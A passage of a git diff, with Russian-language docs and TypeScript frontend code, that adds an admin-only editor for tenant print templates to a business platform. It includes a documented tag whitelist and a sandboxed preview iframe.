++| `POST /:entityKey/:formName/preview` | Выполняет несохранённый шаблон на документе `documentId` с правами вызывающего или на образце |
++
++Сохранение и сброс — одна транзакция с записью `system.print_template_changed` в журнале событий (`internal/application/printtemplates`).
++
++**Что может шаблон.** Автор шаблона — администратор, а данные — того, кто печатает, поэтому шаблон ограничен тем, что нужно печатной форме (`internal/infrastructure/printing/custom.go`, `printed_html.go`):
++
++- шаблон пишет содержимое `<body>`; `<!DOCTYPE>`, `<head>` с политикой и `<title>` добавляет платформа;
++- видны `.FormLabel` и `.Table` — та же подготовленная таблица, что у встроенной формы и DOCX;
++- функции: `eq ne lt le gt ge and or not len index add`; нет `printf`, `call` и своих `{{define}}`/`{{block}}`, поэтому нет рекурсии;
++- `{{range}}` перебирает только поле текущего значения (`.Rows`, `.Values`), не больше 32 циклов; внутри `{{range}}` `{{with}}` берёт только поле текущего значения, шаблоны платформы не подключаются. Так вложенные циклы проходят данные один раз, и работа шаблона ограничена объёмом документа;
++- шаблон — до 64 КиБ, страница — до 4 МиБ; предел проверяется во время вывода;
++- вывод проверяется по белому списку тегов и атрибутов печатного документа: нет ссылок, скриптов, фреймов, форм, `<meta>`, `<base>`, `<link>`, SVG; изображение — только `data:image/…;base64`; в стилях нет `@import`, экранирования и `url()` кроме `data:`.
++
++Нарушение называется ошибкой валидации при сохранении (шаблон проверяется на образце) и при печати. Скомпилированный шаблон кешируется по хешу текста.
++
++## 8. Файловая карта
+ 
+ ```path
+ internal/domain/printing/registry.go — реестр форм
+ internal/domain/printing/data.go, table.go — PrintData и PrintTable
+ internal/infrastructure/printing/renderer.go — HTML-рендерер, FormatRawUnits
++internal/infrastructure/printing/custom.go, printed_html.go — свой шаблон тенанта: правила, пределы, политика страницы
++internal/domain/printing/override.go — шаблон тенанта и порт хранилища
++internal/application/printtemplates/ — список, сохранение, сброс и предпросмотр шаблонов
++internal/infrastructure/storage/postgres/print_template_repo.go — sys_print_templates
++internal/infrastructure/http/v1/auto_print.go — AutoDocument.Print
++configurations/trade/infrastructure/printforms/ — формы «Торговли»
+ internal/infrastructure/printing/templates/ — base.gohtml (styles, table_form), table.gohtml (страница с таблицей)
+ internal/infrastructure/printing/docx_renderer.go — DOCX
+ internal/infrastructure/http/v1/handlers/print.go — DocumentPrintHandler
+ configurations/crypto/infrastructure/http/cryptohttp/cryptohandlers/crypto_invoice_print.go — данные формы инвойса
+ frontend/components/shared/print-menu-button.tsx, frontend/hooks/usePrintForms.ts — UI
++frontend/app/(main)/admin/print-templates/page.tsx, frontend/hooks/usePrintTemplates.ts — шаблоны тенанта
+ ```
+ 
+ ## Связанные документы
+diff --git a/frontend/app/(main)/admin/page.tsx b/frontend/app/(main)/admin/page.tsx
+index b6e02514..4cfc43a0 100644
+--- a/frontend/app/(main)/admin/page.tsx
++++ b/frontend/app/(main)/admin/page.tsx
+@@ -17,6 +17,7 @@ import {
+   Gauge,
+   Plug,
+   Pencil,
++  Printer,
+ } from "lucide-react"
+ import { cn } from "@/lib/utils"
+ import { ScrollArea } from "@/components/ui/scroll-area"
+@@ -111,6 +112,12 @@ const tools: ToolItem[] = [
+     icon: Gauge,
+     href: "/admin/maintenance",
+   },
++  {
++    title: "Шаблоны печатных форм",
++    description: "Свои шаблоны печати документов в HTML и PDF",
++    icon: Printer,
++    href: "/admin/print-templates",
++  },
+ ]
+ 
+ const platformComponents: Record<string, React.ComponentType> = {
+diff --git a/frontend/app/(main)/admin/print-templates/page.tsx b/frontend/app/(main)/admin/print-templates/page.tsx
+new file mode 100644
+index 00000000..7383f604
+--- /dev/null
++++ b/frontend/app/(main)/admin/print-templates/page.tsx
+@@ -0,0 +1,264 @@
++"use client"
++
++import { useState } from "react"
++import { Eye, Loader2, Printer, RotateCcw, Save } from "lucide-react"
++
++import { PermissionGate } from "@/components/auth/permission-gate"
++import {
++  AlertDialog,
++  AlertDialogAction,
++  AlertDialogCancel,
++  AlertDialogContent,
++  AlertDialogDescription,
++  AlertDialogFooter,
++  AlertDialogHeader,
++  AlertDialogTitle,
++} from "@/components/ui/alert-dialog"
++import { Badge } from "@/components/ui/badge"
++import { Button } from "@/components/ui/button"
++import { Collapsible, CollapsibleContent, CollapsibleTrigger } from "@/components/ui/collapsible"
++import { Empty, EmptyDescription, EmptyHeader, EmptyTitle } from "@/components/ui/empty"
++import { Field, FieldDescription, FieldLabel } from "@/components/ui/field"
++import { Input } from "@/components/ui/input"
++import { ScrollArea } from "@/components/ui/scroll-area"
++import { Skeleton } from "@/components/ui/skeleton"
++import { Textarea } from "@/components/ui/textarea"
++import { usePrintTemplates, type PrintTemplateForm } from "@/hooks/usePrintTemplates"
++import { formatDateTime } from "@/lib/format"
++import { SYSTEM_ADMIN } from "@/lib/system-permissions"
++import { cn } from "@/lib/utils"
++import { isSystemAdmin, useAuthStore } from "@/stores/useAuthStore"
++
++// What a template sees and may write, as the server checks it.
++const variables: [string, string][] = [
++  [".FormLabel", "название формы"],
++  [".Table.Title, .Table.Subtitle", "заголовок и «№ … от …»"],
++  [".Table.HeaderRows", "строки реквизитов: {{range .}}{{.Label}} {{.Value}}{{end}}"],
++  [".Table.Columns", "заголовки колонок"],
++  [".Table.Rows", "строки: {{range .Rows}}{{range .Values}}…{{end}}{{end}}"],
++  [".Table.Totals", "итоги: .Label, .Value, .Grand"],
++  [".Table.SignatureBlock.Entries", "подписи: .Role, .Hint"],
++]
++
++function FormList({ forms, selected, onOpen }: { forms: PrintTemplateForm[]; selected: PrintTemplateForm | null; onOpen: (f: PrintTemplateForm) => void }) {
++  if (forms.length === 0) {
++    return (
++      <Empty>
++        <EmptyHeader>
++          <EmptyTitle>Печатных форм нет</EmptyTitle>
++          <EmptyDescription>Документы конфигурации не объявляют печатных форм.</EmptyDescription>
++        </EmptyHeader>
++      </Empty>
++    )
++  }
++  return (
++    <ul className="space-y-1" aria-label="Печатные формы">
++      {forms.map((form) => {
++        const active = selected?.entityKey === form.entityKey && selected.formName === form.formName
++        return (
++          <li key={`${form.entityKey}/${form.formName}`}>
++            <button
++              type="button"
++              aria-current={active ? "true" : undefined}
++              onClick={() => onOpen(form)}
++              className={cn(
++                "flex w-full items-start justify-between gap-2 rounded-md px-3 py-2 text-left text-sm outline-none transition-colors hover:bg-muted/60 focus-visible:ring-[3px] focus-visible:ring-ring/40",
++                active && "bg-muted",
++              )}
++            >
++              <span className="min-w-0">
++                <span className="block truncate font-medium">{form.label}</span>
++                {form.entityLabel !== form.label && <span className="block truncate text-xs text-muted-foreground">{form.entityLabel}</span>}
++              </span>
++              {form.customized ? <Badge variant="secondary">Свой шаблон</Badge> : <Badge variant="outline">Стандартный</Badge>}
++            </button>
++          </li>
++        )
++      })}
++    </ul>
++  )
++}
++
++function PrintTemplatesContent() {
++  const t = usePrintTemplates()
++  const [documentId, setDocumentId] = useState("")
++  const [confirmReset, setConfirmReset] = useState(false)
++  const form = t.selected
++
++  return (
++    <div className="flex h-full flex-col">
++      <div className="flex items-center gap-2.5 border-b border-border px-6 py-4">
++        <Printer className="h-5 w-5 text-primary" />
++        <div>
++          <h1 className="text-base font-semibold tracking-tight">Шаблоны печатных форм</h1>
++          <p className="text-xs text-muted-foreground">Свой шаблон заменяет страницу формы в HTML и PDF для всех пользователей. DOCX остаётся стандартным</p>
++        </div>
++      </div>
++      <ScrollArea className="flex-1 [&_[data-radix-scroll-area-viewport]>div]:!block [&_[data-radix-scroll-area-viewport]>div]:!min-w-0">
++        <div className="mx-auto grid max-w-7xl gap-6 p-6 lg:grid-cols-[18rem_minmax(0,1fr)]">
++          <section aria-label="Список форм">
++            {t.listError ? (
++              <div role="alert" className="space-y-2 text-sm text-destructive">
++                <p>{t.listError}</p>
++                <Button size="sm" variant="outline" onClick={() => void t.reload()}>Повторить</Button>
++              </div>
++            ) : t.forms === null ? (
++              <Skeleton className="h-40 w-full" />
++            ) : (
++              <FormList forms={t.forms} selected={form} onOpen={(f) => { setDocumentId(""); void t.open(f) }} />
++            )}
++          </section>
++
++          <section aria-label="Шаблон формы" className="min-w-0 space-y-4">
++            {!form ? (
++              t.loading ? <Skeleton className="h-96 w-full" /> : (
++                <Empty>
++                  <EmptyHeader>
++                    <EmptyTitle>Выберите печатную форму</EmptyTitle>
++                    <EmptyDescription>Шаблон формы откроется здесь. Без своего шаблона показана стандартная страница.</EmptyDescription>
++                  </EmptyHeader>
++                </Empty>
++              )
++            ) : (
++              <>
++                <div className="flex flex-wrap items-start justify-between gap-3">
++                  <div>
++                    <h2 className="text-sm font-semibold">{form.entityLabel === form.label ? form.label : `${form.label} · ${form.entityLabel}`}</h2>
++                    <p className="text-xs text-muted-foreground">
++                      {form.customized
++                        ? `Свой шаблон, версия ${form.version}${form.updatedAt ? `, изменён ${formatDateTime(form.updatedAt)}` : ""}`
++                        : "Печатается по стандартному шаблону"}
++                    </p>
++                  </div>
++                  <div className="flex flex-wrap items-center gap-2">
++                    {form.customized && (
++                      <Button size="sm" variant="outline" disabled={t.busy !== null} onClick={() => setConfirmReset(true)}>
++                        <RotateCcw data-icon="inline-start" />Вернуть стандартный
++                      </Button>
++                    )}
++                    <Button size="sm" disabled={t.busy !== null || !t.dirty} onClick={() => void t.save()}>
++                      {t.busy === "save" ? <Loader2 data-icon="inline-start" className="animate-spin" /> : <Save data-icon="inline-start" />}
++                      Сохранить шаблон
++                    </Button>
++                  </div>
++                </div>
++
++                <Field>
++                  <FieldLabel htmlFor="print-template-body">Шаблон (Go html/template)</FieldLabel>
++                  <Textarea
++                    id="print-template-body"
++                    value={t.body}
++                    spellCheck={false}
++                    onChange={(e) => t.setBody(e.target.value)}
++                    onKeyDown={(e) => {
++                      if (e.key === "Enter" && (e.ctrlKey || e.metaKey)) {
++                        e.preventDefault()
++                        void t.preview(documentId)
++                      }
++                    }}
++                    className="min-h-72 font-mono text-xs leading-relaxed"
++                  />
++                  <FieldDescription>
++                    Шаблон пишет содержимое страницы. Ctrl+Enter — показать. Ссылки, скрипты, формы, фреймы и внешние ресурсы запрещены: изображения только встроенные (data:).
++                  </FieldDescription>
++                </Field>
++
++                {t.error && (
++                  <div role="alert" className="rounded-md border border-destructive/40 bg-destructive/10 px-3 py-2 text-xs text-destructive">
++                    {t.error}
++                  </div>
++                )}
++
++                <Collapsible>
++                  <CollapsibleTrigger className="text-xs font-medium text-primary underline-offset-4 hover:underline">
++                    Что доступно в шаблоне
++                  </CollapsibleTrigger>
++                  <CollapsibleContent className="mt-2 space-y-2 text-xs text-muted-foreground">
++                    <dl className="grid grid-cols-[max-content_1fr] gap-x-4 gap-y-1">
++                      {variables.map(([name, hint]) => (
++                        <div key={name} className="contents">
++                          <dt className="font-mono text-foreground">{name}</dt>
++                          <dd>{hint}</dd>
++                        </div>
++                      ))}
++                    </dl>
++                    <p>
++                      Шаблоны платформы: <code>{`{{template "styles"}}`}</code> и <code>{`{{template "table_form" .}}`}</code>.
++                      Функции: eq, ne, lt, le, gt, ge, and, or, not, len, index, add. {"{{range}}"} перебирает поле текущего значения, не больше 32 циклов.
++                    </p>
++                  </CollapsibleContent>
++                </Collapsible>
++
++                <div className="flex flex-wrap items-end gap-2">
++                  <Field className="w-full max-w-sm">
++                    <FieldLabel htmlFor="print-template-document">Документ для предпросмотра</FieldLabel>
++                    <Input
++                      id="print-template-document"
++                      value={documentId}
++                      placeholder="ID документа из адреса его формы"
++                      onChange={(e) => setDocumentId(e.target.value)}
++                    />
++                  </Field>
++                  <Button size="sm" variant="outline" disabled={t.busy !== null} onClick={() => void t.preview(documentId)}>
++                    {t.busy === "preview" ? <Loader2 data-icon="inline-start" className="animate-spin" /> : <Eye data-icon="inline-start" />}
++                    {documentId.trim() ? "Показать на документе" : "Показать на образце"}
++                  </Button>
++                </div>
++
++                {t.previewHTML !== null && (
++                  // No scripts, no origin: the page shows, nothing in it runs.
++                  <iframe
++                    title="Предпросмотр печатной формы"
++                    sandbox=""
++                    srcDoc={t.previewHTML}
++                    className="h-[36rem] w-full rounded-md border bg-white"
++                  />
++                )}
++              </>
++            )}
++          </section>
++        </div>
++      </ScrollArea>
++
++      <AlertDialog open={confirmReset} onOpenChange={setConfirmReset}>
++        <AlertDialogContent>
++          <AlertDialogHeader>
++            <AlertDialogTitle>Вернуть стандартный шаблон?</AlertDialogTitle>
++            <AlertDialogDescription>
++              Свой шаблон формы «{form?.label}» будет удалён, и все пользователи будут печатать её по стандартному шаблону.
++            </AlertDialogDescription>
++          </AlertDialogHeader>
++          <AlertDialogFooter>
++            <AlertDialogCancel>Отмена</AlertDialogCancel>
++            <AlertDialogAction onClick={() => void t.reset()}>Вернуть стандартный</AlertDialogAction>
++          </AlertDialogFooter>
++        </AlertDialogContent>
++      </AlertDialog>
++    </div>
++  )
++}
++
++// The server lets the administrator's role change what everyone prints, not
++// a granted system:admin.
++function AdminOnly() {
++  const admin = useAuthStore((s) => isSystemAdmin(s.user))
++  if (!admin) {
++    return (
++      <Empty>
++        <EmptyHeader>
++          <EmptyTitle>Шаблоны печатных форм меняет администратор системы</EmptyTitle>
++          <EmptyDescription>Обратитесь к администратору, чтобы изменить печатную форму.</EmptyDescription>
++        </EmptyHeader>
++      </Empty>
++    )
++  }
++  return <PrintTemplatesContent />
++}
++
++export default function PrintTemplatesPage() {
++  return (
++    <PermissionGate permission={SYSTEM_ADMIN} subject="шаблонам печатных форм">
++      <AdminOnly />
++    </PermissionGate>
++  )
++}
+diff --git a/frontend/configuration/trade/lib/generated/http-contract-routes.ts b/frontend/configuration/trade/lib/generated/http-contract-routes.ts
+index 1d36b545..e32eb2c1 100644
+--- a/frontend/configuration/trade/lib/generated/http-contract-routes.ts
++++ b/frontend/configuration/trade/lib/generated/http-contract-routes.ts
+@@ -122,6 +122,8 @@ export const httpRoutes = [
+   { scope: "api", method: "POST", path: "/document/customer-order/:id/unpost", request: null, requestFields: null, responseParts: ["goods"], response: Wire.CustomerOrderResponseSchema },
+   { scope: "api", method: "PUT", path: "/document/customer-order/:id/repost", request: Wire.UpdateCustomerOrderRequestSchema, requestFields: ["number", "date", "description", "attributes", "organizationId", "payerId", "contractId", "customerId", "warehouseId", "currencyId", "priceTypeId", "stateId", "goods", "version"], responseParts: ["goods"], requestParts: { "goods": ["lineId", "itemId", "quantity", "reserve", "price", "amount"] }, response: Wire.CustomerOrderResponseSchema },
+   { scope: "api", method: "GET", path: "/document/customer-order/:id/movements", request: null, requestFields: null, response: Platform.DocumentMovementsResponseSchema },
++  { scope: "api", method: "GET", path: "/document/customer-order/print-forms", request: null, requestFields: null, response: Platform.PrintFormsResponseSchema },
++  { scope: "api", method: "GET", path: "/document/customer-order/:id/print", request: null, requestFields: null, response: null },
+   { scope: "api", method: "POST", path: "/document/customer-order/batch-action", request: Platform.BatchActionRequestSchema, requestFields: ["ids", "action"], response: Platform.BatchActionResponseSchema },
+   { scope: "api", method: "POST", path: "/document/customer-order/batch-action-by-filter", request: Platform.BatchActionByFilterRequestSchema, requestFields: ["filter", "action", "excludeIds", "includeDeleted", "orderBy", "search"], requestParts: { "filter": ["field", "fieldType", "operator", "value"] }, response: Platform.BatchActionResponseSchema },
+   { scope: "api", method: "GET", path: "/document/customer-order/:id/status-history", request: null, requestFields: null, response: Platform.DocumentStatusHistoryResponseSchema },
+@@ -150,6 +152,8 @@ export const httpRoutes = [
+   { scope: "api", method: "POST", path: "/document/goods-issue/:id/unpost", request: null, requestFields: null, responseParts: ["goods"], response: Wire.GoodsIssueResponseSchema },
+   { scope: "api", method: "PUT", path: "/document/goods-issue/:id/repost", request: Wire.UpdateGoodsIssueRequestSchema, requestFields: ["number", "date", "description", "attributes", "basis", "organizationId", "payerId", "contractId", "customerId", "warehouseId", "currencyId", "customerOrderId", "goods", "version"], responseParts: ["goods"], requestParts: { "goods": ["lineId", "itemId", "quantity", "reserve", "price", "amount", "orderLine"] }, response: Wire.GoodsIssueResponseSchema },
+   { scope: "api", method: "GET", path: "/document/goods-issue/:id/movements", request: null, requestFields: null, response: Platform.DocumentMovementsResponseSchema },
++  { scope: "api", method: "GET", path: "/document/goods-issue/print-forms", request: null, requestFields: null, response: Platform.PrintFormsResponseSchema },
++  { scope: "api", method: "GET", path: "/document/goods-issue/:id/print", request: null, requestFields: null, response: null },
+   { scope: "api", method: "POST", path: "/document/goods-issue/batch-action", request: Platform.BatchActionRequestSchema, requestFields: ["ids", "action"], response: Platform.BatchActionResponseSchema },
+   { scope: "api", method: "POST", path: "/document/goods-issue/batch-action-by-filter", request: Platform.BatchActionByFilterRequestSchema, requestFields: ["filter", "action", "excludeIds", "includeDeleted", "orderBy", "search"], requestParts: { "filter": ["field", "fieldType", "operator", "value"] }, response: Platform.BatchActionResponseSchema },
+   { scope: "api", method: "GET", path: "/document/goods-issue/based-on/customer_order/:id", request: null, requestFields: null, responseParts: ["goods"], response: Wire.GoodsIssueResponseSchema },
+diff --git a/frontend/hooks/usePrintTemplates.ts b/frontend/hooks/usePrintTemplates.ts
+new file mode 100644
+index 00000000..be5dc0aa
+--- /dev/null
++++ b/frontend/hooks/usePrintTemplates.ts
+@@ -0,0 +1,120 @@
++"use client"
++
++import { useCallback, useEffect, useState } from "react"
++import { toast } from "sonner"
++
++import { api } from "@/lib/api"
++import type { PrintTemplateForm } from "@/types/generated/http-contracts"
++
++export type { PrintTemplateForm }
++
++const formKey = (form: Pick<PrintTemplateForm, "entityKey" | "formName">) => `${form.entityKey}/${form.formName}`
++
++/**
++ * The tenant's templates of print forms: the list of forms, the template of
++ * the chosen one with its version, saving over that version, resetting to the
++ * built-in page and previewing a template that is not saved yet.
++ */
++export function usePrintTemplates() {
++  const [forms, setForms] = useState<PrintTemplateForm[] | null>(null)
++  const [listError, setListError] = useState<string | null>(null)
++  const [selected, setSelected] = useState<PrintTemplateForm | null>(null)
++  const [saved, setSaved] = useState("")
++  const [body, setBody] = useState("")
++  const [loading, setLoading] = useState(false)
++  const [busy, setBusy] = useState<"save" | "reset" | "preview" | null>(null)
++  const [error, setError] = useState<string | null>(null)
++  const [previewHTML, setPreviewHTML] = useState<string | null>(null)
++
++  const reload = useCallback(async () => {
++    try {
++      setForms((await api.system.printTemplates.list()).items)
++      setListError(null)
++    } catch (err) {
++      setListError(err instanceof Error ? err.message : "Не удалось загрузить печатные формы")
++    }
++  }, [])
++
++  useEffect(() => {
++    let cancelled = false
++    api.system.printTemplates.list().then(
++      (res) => { if (!cancelled) setForms(res.items) },
++      (err) => { if (!cancelled) setListError(err instanceof Error ? err.message : "Не удалось загрузить печатные формы") },
++    )
++    return () => { cancelled = true }
++  }, [])
++
++  const applyLoaded = useCallback((form: PrintTemplateForm, text: string) => {
++    setSelected(form)
++    setSaved(text)
++    setBody(text)
++    setForms((all) => all?.map((f) => (formKey(f) === formKey(form) ? form : f)) ?? null)
++  }, [])
++
++  const open = useCallback(async (form: PrintTemplateForm) => {
++    setLoading(true)
++    setError(null)
++    setPreviewHTML(null)
++    try {
++      const res = await api.system.printTemplates.get(form.entityKey, form.formName)
++      applyLoaded(res.form, res.body)
++    } catch (err) {
++      setError(err instanceof Error ? err.message : "Не удалось открыть шаблон")
++    } finally {
++      setLoading(false)
++    }
++  }, [applyLoaded])
++
++  const save = useCallback(async () => {
++    if (!selected) return
++    setBusy("save")
++    setError(null)
++    try {
++      const res = await api.system.printTemplates.save(selected.entityKey, selected.formName, { body, version: selected.version })
++      applyLoaded(res.form, res.body)
++      toast.success(`Шаблон формы «${res.form.label}» сохранён`)
++    } catch (err) {
++      setError(err instanceof Error ? err.message : "Не удалось сохранить шаблон")
++    } finally {
++      setBusy(null)
++    }
++  }, [selected, body, applyLoaded])
++
++  const reset = useCallback(async () => {
++    if (!selected?.customized) return
++    setBusy("reset")
++    setError(null)
++    try {
++      const res = await api.system.printTemplates.reset(selected.entityKey, selected.formName, { version: selected.version })
++      applyLoaded(res.form, res.body)
++      setPreviewHTML(null)
++      toast.success(`Форма «${res.form.label}» печатается по стандартному шаблону`)
++    } catch (err) {
++      setError(err instanceof Error ? err.message : "Не удалось вернуть стандартный шаблон")
++    } finally {
++      setBusy(null)
++    }
++  }, [selected, applyLoaded])
++
++  const preview = useCallback(async (documentId: string) => {
++    if (!selected) return
++    setBusy("preview")
++    setError(null)
++    try {
++      const res = await api.system.printTemplates.preview(selected.entityKey, selected.formName, {
++        body, documentId: documentId.trim() || null,
++      })
++      setPreviewHTML(res.html)
++    } catch (err) {
++      setPreviewHTML(null)
++      setError(err instanceof Error ? err.message : "Не удалось показать печатную форму")
++    } finally {
++      setBusy(null)
++    }
++  }, [selected, body])
++
++  return {
++    forms, listError, reload, selected, open, loading, body, setBody, dirty: body !== saved,
++    busy, error, save, reset, preview, previewHTML,
++  }
++}
+diff --git a/frontend/lib/api/system.ts b/frontend/lib/api/system.ts
+index 72044cff..75140a7c 100644
+--- a/frontend/lib/api/system.ts
++++ b/frontend/lib/api/system.ts
+@@ -13,6 +13,9 @@ export const searchApi = {
+         ).then(value => wireSchemas.PreviewResponseSchema.parse(value)),
+ }
+ 
++const printTemplatePath = (entityKey: string, formName: string) =>
++    `/system/print-templates/${encodeURIComponent(entityKey)}/${encodeURIComponent(formName)}`
++
+ export const systemApi = {
+     /** Public endpoint — no auth/tenant required. */
+     version: async (): Promise<{ version: string; buildTime: string; expectedSchemaVersion: number }> => {
+@@ -128,6 +131,27 @@ export const systemApi = {
+                 { method: "POST" }
+             ).then(value => wireSchemas.AnalyzeRegistersResponseSchema.parse(value)),
+     },
++
++    printTemplates: {
++        list: () =>
++            apiFetch<import("@/types/generated/http-contracts").PrintTemplateListResponse>("/system/print-templates")
++                .then(value => wireSchemas.PrintTemplateListResponseSchema.parse(value)),
++        get: (entityKey: string, formName: string) =>
++            apiFetch<import("@/types/generated/http-contracts").PrintTemplateResponse>(printTemplatePath(entityKey, formName))
++                .then(value => wireSchemas.PrintTemplateResponseSchema.parse(value)),
++        save: (entityKey: string, formName: string, req: import("@/types/generated/http-contracts").SavePrintTemplateRequest) =>
++            apiFetch<import("@/types/generated/http-contracts").PrintTemplateResponse>(
++                printTemplatePath(entityKey, formName), { method: "PUT", body: JSON.stringify(req) }
++            ).then(value => wireSchemas.PrintTemplateResponseSchema.parse(value)),
++        reset: (entityKey: string, formName: string, req: import("@/types/generated/http-contracts").ResetPrintTemplateRequest) =>
++            apiFetch<import("@/types/generated/http-contracts").PrintTemplateResponse>(
++                `${printTemplatePath(entityKey, formName)}/reset`, { method: "POST", body: JSON.stringify(req) }
++            ).then(value => wireSchemas.PrintTemplateResponseSchema.parse(value)),
++        preview: (entityKey: string, formName: string, req: import("@/types/generated/http-contracts").PreviewPrintTemplateRequest) =>
++            apiFetch<import("@/types/generated/http-contracts").PreviewPrintTemplateResponse>(
++                `${printTemplatePath(entityKey, formName)}/preview`, { method: "POST", body: JSON.stringify(req) }
++            ).then(value => wireSchemas.PreviewPrintTemplateResponseSchema.parse(value)),
++    },
+ }
+ 
+ export const adminApi = {
+diff --git a/frontend/lib/entity-icon.ts b/frontend/lib/entity-icon.ts
+index 0fe1a86a..18239411 100644
+--- a/frontend/lib/entity-icon.ts
++++ b/frontend/lib/entity-icon.ts
+@@ -21,6 +21,7 @@ import {
+   LayoutDashboard,
+   ListChecks,
+   Plug,
++  Printer,
+   Rss,
+   ScrollText,
+   Search,
+@@ -68,6 +69,7 @@ let pageIcons: [prefix: string, icon: LucideIcon][] = ([
+   ["/admin/event-log", ScrollText],
+   ["/admin/worker-jobs", Activity],
+   ["/admin/maintenance", Gauge],
++  ["/admin/print-templates", Printer],
+   ["/admin/automation-rules", Workflow],
+   ["/admin/batch-modify", ListChecks],
+   ["/admin/find-references", Search],
+diff --git a/frontend/lib/generated/http-contract-routes.ts b/frontend/lib/generated/http-contract-routes.ts
+index 70803215..8c7e8715 100644
+--- a/frontend/lib/generated/http-contract-routes.ts
++++ b/frontend/lib/generated/http-contract-routes.ts
+@@ -53,6 +53,11 @@ export const httpRoutes = [
+   { scope: "api", method: "GET", path: "/system/diagnostics/registers/integrity", request: null, requestFields: null, response: Wire.RegisterIntegrityCheckResponseSchema },
+   { scope: "api", method: "POST", path: "/system/diagnostics/registers/:key/rebuild", request: null, requestFields: null, response: Wire.RebuildRegisterBalancesResponseSchema },
+   { scope: "api", method: "POST", path: "/system/diagnostics/registers/analyze", request: null, requestFields: null, response: Wire.AnalyzeRegistersResponseSchema },
++  { scope: "api", method: "GET", path: "/system/print-templates", request: null, requestFields: null, response: Wire.PrintTemplateListResponseSchema },
++  { scope: "api", method: "GET", path: "/system/print-templates/:entityKey/:formName", request: null, requestFields: null, response: Wire.PrintTemplateResponseSchema },
++  { scope: "api", method: "PUT", path: "/system/print-templates/:entityKey/:formName", request: Wire.SavePrintTemplateRequestSchema, requestFields: ["body", "version"], response: Wire.PrintTemplateResponseSchema },
++  { scope: "api", method: "POST", path: "/system/print-templates/:entityKey/:formName/reset", request: Wire.ResetPrintTemplateRequestSchema, requestFields: ["version"], response: Wire.PrintTemplateResponseSchema },
++  { scope: "api", method: "POST", path: "/system/print-templates/:entityKey/:formName/preview", request: Wire.PreviewPrintTemplateRequestSchema, requestFields: ["body", "documentId"], response: Wire.PreviewPrintTemplateResponseSchema },
+   { scope: "api", method: "GET", path: "/system/notifications", request: null, requestFields: null, response: Wire.NotificationListResponseSchema },
+   { scope: "api", method: "PUT", path: "/system/notifications/mark-all-read", request: null, requestFields: null, response: null },
+   { scope: "api", method: "PUT", path: "/system/notifications/:id/read", request: null, requestFields: null, response: null },
+diff --git a/frontend/lib/generated/http-contract-schemas.ts b/frontend/lib/generated/http-contract-schemas.ts
+index a082ca56..c53e351b 100644
+--- a/frontend/lib/generated/http-contract-schemas.ts
++++ b/frontend/lib/generated/http-contract-schemas.ts
+@@ -1746,6 +1746,15 @@ export const PostgresRefDisplaySchema: z.ZodType<Wire.PostgresRefDisplay> = z.la
+   "code": z.string().optional(),
+ }))
+ 
++export const PreviewPrintTemplateRequestSchema: z.ZodType<Wire.PreviewPrintTemplateRequest> = z.lazy(() => z.strictObject({
++  "body": z.string(),
++  "documentId": z.string().nullable().optional(),
++}))
++
++export const PreviewPrintTemplateResponseSchema: z.ZodType<Wire.PreviewPrintTemplateResponse> = z.lazy(() => z.object({
++  "html": z.string(),
++}))
++
+ export const PreviewResponseSchema: z.ZodType<Wire.PreviewResponse> = z.lazy(() => z.object({
+   "entityType": z.string(),
+   "entityKey": z.string(),
+@@ -1759,6 +1768,27 @@ export const PreviewResponseSchema: z.ZodType<Wire.PreviewResponse> = z.lazy(()
+ 
+ export const PrintFormsResponseSchema: z.ZodType<Wire.PrintFormsResponse> = z.lazy(() => z.array(PrintingPrintFormSummarySchema))
+ 
++export const PrintTemplateFormSchema: z.ZodType<Wire.PrintTemplateForm> = z.lazy(() => z.object({
++  "entityKey": z.string(),
++  "entityLabel": z.string(),
++  "formName": z.string(),
++  "label": z.string(),
++  "paperSize": z.string(),
++  "customized": z.boolean(),
++  "version": z.number().int(),
++  "updatedBy": z.string().nullable(),
++  "updatedAt": z.string().nullable(),
++}))
++
++export const PrintTemplateListResponseSchema: z.ZodType<Wire.PrintTemplateListResponse> = z.lazy(() => z.object({
++  "items": z.array(PrintTemplateFormSchema),
++}))
++
++export const PrintTemplateResponseSchema: z.ZodType<Wire.PrintTemplateResponse> = z.lazy(() => z.object({
++  "form": PrintTemplateFormSchema,
++  "body": z.string(),
++}))
++
+ export const PrintingPrintFormSummarySchema: z.ZodType<Wire.PrintingPrintFormSummary> = z.lazy(() => z.object({
+   "name": z.string(),
+   "label": z.string(),
+@@ -2006,6 +2036,10 @@ export const ReportMetadataResponseSchema: z.ZodType<Wire.ReportMetadataResponse
+   "drillDown": ContractReportDrillDownSchema.optional(),
+ }))
+ 
++export const ResetPrintTemplateRequestSchema: z.ZodType<Wire.ResetPrintTemplateRequest> = z.lazy(() => z.strictObject({
++  "version": z.number().int().optional(),
++}))
++
+ export const ResolveRefsRequestSchema: z.ZodType<Wire.ResolveRefsRequest> = z.lazy(() => z.strictObject({
+   "refs": z.array(DomainRefResolveRequestInputSchema),
+ }))
+@@ -2042,6 +2076,11 @@ export const RoleResponseSchema: z.ZodType<Wire.RoleResponse> = z.lazy(() => z.o
+   "userCount": z.number().int().optional(),
+ }))
+ 
++export const SavePrintTemplateRequestSchema: z.ZodType<Wire.SavePrintTemplateRequest> = z.lazy(() => z.strictObject({
++  "body": z.string(),
++  "version": z.number().int().optional(),
++}))
++
+ export const SearchPreviewFieldSchema: z.ZodType<Wire.SearchPreviewField> = z.lazy(() => z.object({
+   "label": z.string(),
+   "value": z.string(),
+diff --git a/frontend/lib/navigation.ts b/frontend/lib/navigation.ts
+index 8b3c3c68..5b27108d 100644
+--- a/frontend/lib/navigation.ts
++++ b/frontend/lib/navigation.ts
+@@ -15,6 +15,7 @@ import {
+   Gauge,
+   HelpCircle,
+   Plus,
++  Printer,
+   ScrollText,
+   Settings,
+   ShieldCheck,
+@@ -144,6 +145,7 @@ const platformNavigation: Navigation = {
+     { title: "Журнал событий", url: "/admin/event-log", icon: ScrollText, permission: EVENT_LOG_READ },
+     { title: "Задачи воркера", url: "/admin/worker-jobs", icon: Activity, permission: WORKER_JOB_READ },
+     { title: "Диагностика и обслуживание", url: "/admin/maintenance", icon: Gauge, permission: SYSTEM_ADMIN },
++    { title: "Шаблоны печатных форм", url: "/admin/print-templates", icon: Printer, permission: SYSTEM_ADMIN },
+     { title: "Загрузка регистров", url: "/registers/imports", icon: FileUp, permission: REGISTER_IMPORT_ANY },
+     { title: "Помощь", url: "/help", icon: HelpCircle },
+   ],
+@@ -167,6 +169,7 @@ const platformNavigation: Navigation = {
+     { id: "sys:event-log", label: "Журнал событий", url: "/admin/event-log", keywords: "журнал событий лог event log", section: "system", permission: EVENT_LOG_READ },
